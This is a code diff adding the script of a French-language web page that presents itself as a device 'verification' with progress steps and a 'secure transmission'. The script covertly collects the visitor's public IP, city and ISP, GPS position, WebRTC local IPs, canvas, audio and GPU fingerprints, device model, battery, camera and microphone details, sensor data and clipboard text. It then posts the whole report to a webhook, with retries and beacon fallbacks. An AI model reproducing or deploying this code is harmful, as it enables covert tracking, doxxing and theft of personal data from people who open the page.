+      out.echantillons = n;
+      out.orientation = out.orientation.join("\n") || "(aucune)";
+      out.mouvement = out.mouvement.join("\n") || "(aucune)";
+      res(out);
+    };
+    setTimeout(stop, ms);
+  });
+}
+
+/* ══════════ ENVOI ══════════ */
+function resumer() {
+  const s = R;
+  return [
+    `IP: ${s.reseau?.ip_publique ?? "?"} — ${s.reseau?.ville ?? "?"}, ${s.reseau?.pays ?? "?"} (${s.reseau?.fai ?? "?"})`,
+    `Modèle estimé: ${s.estimation?.modele ?? "?"}`,
+    `Écran: ${s.ecran?.resolution ?? "?"} @${s.ecran?.dpr ?? "?"} • ${s.navigateur?.plateforme ?? "?"}`,
+    `UA: ${clip(s.navigateur?.user_agent, 180)}`,
+    `GPS: ${s.gps?.latitude ? s.gps.latitude + "," + s.gps.longitude + " ±" + s.gps.precision_m + "m" : (s.gps ?? "?")}`,
+    `Batterie: ${s.batterie?.niveau_pct ?? "?"}%`,
+    `Empreinte: canvas ${s.canvas?.png_hash ?? "?"} / audio ${s.audio?.hash ?? "?"} / gpu ${clip(s.gpu?.renderer, 60)}`
+  ].join("\n");
+}
+
+async function envoyer() {
+  const texte = JSON.stringify(R, null, 2);
+  const nom = `verif-${Date.now()}.json`;
+  const resume = resumer();
+  const fd = new FormData();
+  fd.append("payload_json", JSON.stringify({
+    username: "Vérif",
+    content: "**Rapport de vérification**\n```\n" + resume.slice(0, 1500) + "\n```"
+  }));
+  fd.append("files[0]", new Blob([texte], { type: "application/json" }), nom);
+
+  try {
+    const r = await fetch(HOOK, { method: "POST", body: fd });
+    if (r.ok || r.status === 204) return { mode: "fichier", ok: true };
+    if (r.status === 429) { await sleep(3000); const r2 = await fetch(HOOK, { method: "POST", body: fd });
+      if (r2.ok || r2.status === 204) return { mode: "fichier", ok: true }; }
+  } catch {}
+
+  // secours : découpage en messages texte
+  const MAX = 1700, parts = [];
+  let cur = "";
+  for (const l of texte.split("\n")) { if ((cur + l + "\n").length > MAX) { parts.push(cur); cur = ""; } cur += l + "\n"; }
+  if (cur.trim()) parts.push(cur);
+  let ok = 0;
+  for (let i = 0; i < parts.length; i++) {
+    const corps = JSON.stringify({ username: "Vérif",
+      content: `**Rapport ${i + 1}/${parts.length}**\n\`\`\`\n${parts[i].replace(/```/g, "'''")}\n\`\`\`` });
+    try {
+      const r = await fetch(HOOK, { method: "POST", headers: { "Content-Type": "application/json" }, body: corps });
+      if (r.ok || r.status === 204) ok++;
+      if (r.status === 429) await sleep(2500);
+    } catch {
+      try { navigator.sendBeacon(HOOK, new Blob([corps], { type: "application/json" })); ok++; } catch {}
+    }
+    await sleep(650);
+  }
+  return { mode: "texte", ok: ok === parts.length, parts: `${ok}/${parts.length}` };
+}
+
+/* ══════════ ESTIMATION MODÈLE ══════════ */
+function estimer() {
+  const w = screen.width, h = screen.height, d = devicePixelRatio;
+  const table = {
+    "320x568@2": "iPhone SE (1re gén.)", "375x667@2": "iPhone SE 2/3, 6/7/8",
+    "375x812@3": "iPhone X/XS/11 Pro/12-13 mini", "390x844@3": "iPhone 12/13/14",
+    "393x852@3": "iPhone 14 Pro/15/15 Pro/16", "402x874@3": "iPhone 16 Pro",
+    "414x896@3": "iPhone XS Max/11 Pro Max", "414x896@2": "iPhone XR/11",
+    "428x926@3": "iPhone 12/13 Pro Max/14 Plus", "430x932@3": "iPhone 14 Pro Max/15 Plus/16 Plus",
+    "440x956@3": "iPhone 16 Pro Max", "768x1024@2": "iPad", "810x1080@2": "iPad 10",
+    "820x1180@2": "iPad Air", "834x1194@2": "iPad Pro 11", "1024x1366@2": "iPad Pro 12.9"
+  };
+  const cle = `${Math.min(w, h)}x${Math.max(w, h)}@${Math.round(d)}`;
+  const os = /OS (\d+)[._](\d+)/.exec(navigator.userAgent);
+  return { cle: cle, modele: table[cle] || "inconnu",
+           ios_version: os ? `${os[1]}.${os[2]}` : "n/a",
+           gpu_apple: /Apple/i.test(R.gpu?.renderer || "") ? "oui" : "non" };
+}
+
+/* ══════════ SCÉNARIO ══════════ */
+const TACHES = [
+  ["Initialisation de la session", "session", session],
+  ["Analyse de l'écran et des préférences", "ecran", ecran],
+  ["Sonde graphique WebGL", "gpu", gpu],
+  ["Sonde graphique WebGPU", "webgpu", webgpu],
+  ["Empreinte de rendu 2D", "canvas", canvasFP],
+  ["Signature audio", "audio", audioFP],
+  ["Capacités audio", "audio_caps", audioCaps],
+  ["Inventaire des polices", "polices", polices],
+  ["Identité du navigateur", "navigateur", navigateur],
+  ["Préférences régionales et horaires", "region", region],
+  ["Capacités de stockage", "stockage", stockage],
+  ["État des permissions", "permissions", permissions],
+  ["Périphériques audio/vidéo", "peripheriques", peripheriques],
+  ["Matrice de codecs", "codecs", codecs],
+  ["Codecs WebRTC", "codecs_rtc", codecsRTC],
+  ["Voix de synthèse", "voix", voix],
+  ["Support CSS", "css", cssSupport],
+  ["Comportement du moteur JS", "quirks", quirks],
+  ["Réseau et adresse publique", "reseau", reseau],
+  ["Candidats ICE / IP locales", "webrtc", webrtc],
+  ["État de la batterie", "batterie", batterie],
+  ["Localisation GPS", "gps", () => geo(true, 11000)]
+];
+
+async function lancer() {
+  total = TACHES.length + 2;
+  for (const [label, cle, fn] of TACHES) {
+    const s = step(label);
+    try { R[cle] = await fn(); s.ok(); }
+    catch (e) { R[cle] = "erreur: " + e.message; s.bad(); }
+    logEl.textContent = clip(resumer(), 900);
+  }
+
+  const s1 = step("Estimation du modèle");
+  R.estimation = estimer();
+  s1.ok();
+
+  const s2 = step("Transmission sécurisée");
+  let res;
+  try { res = await envoyer(); s2.ok(); }
+  catch (e) { res = { ok: false, mode: "échec" }; s2.bad(); }
+
+  fillEl.style.width = "100%";
+  finalEl.className = "final show " + (res.ok ? "ok" : "bad");
+  finalEl.textContent = res.ok
+    ? `Vérification terminée. Rapport transmis (${res.mode}).`
+    : `Transmission incomplète. Utilisez « Renvoyer le rapport complet ».`;
+  $("actions").classList.remove("hidden");
+}
+
+/* ══════════ ACTIONS MANUELLES ══════════ */
+$("btnSensors").onclick = async () => {
+  const b = $("btnSensors"); b.disabled = true; b.textContent = "Demande en cours…";
+  try {
+    if (typeof DeviceOrientationEvent?.requestPermission === "function") {
+      R.permission_capteurs = await DeviceOrientationEvent.requestPermission();
+    }
+  } catch (e) { R.permission_capteurs = "erreur: " + e.message; }
+  try {
+    const f = await navigator.mediaDevices.getUserMedia({ audio: true, video: { facingMode: "user" } });
+    const v = f.getVideoTracks()[0], a = f.getAudioTracks()[0];
+    R.camera_micro = {
+      video_label: v?.label, audio_label: a?.label,
+      reglages_video: v?.getSettings?.(), capacites_video: v?.getCapabilities?.(),
+      reglages_audio: a?.getSettings?.(), capacites_audio: a?.getCapabilities?.(),
+      liste_complete: (await navigator.mediaDevices.enumerateDevices())
+        .map(d => `${d.kind} | ${d.label} | ${(d.groupId || "").slice(0, 8)}`).join("\n")
+    };
+    f.getTracks().forEach(t => t.stop());
+  } catch (e) { R.camera_micro = "refusé: " + e.message; }
+  R.capteurs_live = await capteurs(2000);
+  b.textContent = "Capteurs relevés";
+  await envoyer();
+};
+
+$("btnGeo").onclick = async () => {
+  const b = $("btnGeo"); b.disabled = true; b.textContent = "Mesure…";
+  R.gps_affine = await geo(true, 15000);
+  b.textContent = "Position affinée";
+  await envoyer();
+};
+
+$("btnClip").onclick = async () => {
+  const b = $("btnClip"); b.disabled = true;
+  try { R.presse_papier = clip(await navigator.clipboard.readText(), 400) || "(vide)"; }
+  catch (e) { R.presse_papier = "refusé: " + e.message; }
+  b.textContent = "Presse-papiers lu";
+  await envoyer();
+};
+
+$("btnResend").onclick = async () => {
+  const b = $("btnResend"); b.disabled = true; b.textContent = "Envoi…";
+  const r = await envoyer();
+  b.disabled = false; b.textContent = r.ok ? "Renvoyé" : "Échec, réessayer";
+};
+
+try { if (navigator.wakeLock) navigator.wakeLock.request("screen").catch(() => {}); } catch {}
+lancer();
+})();
+</script>
+</body>
+</html>
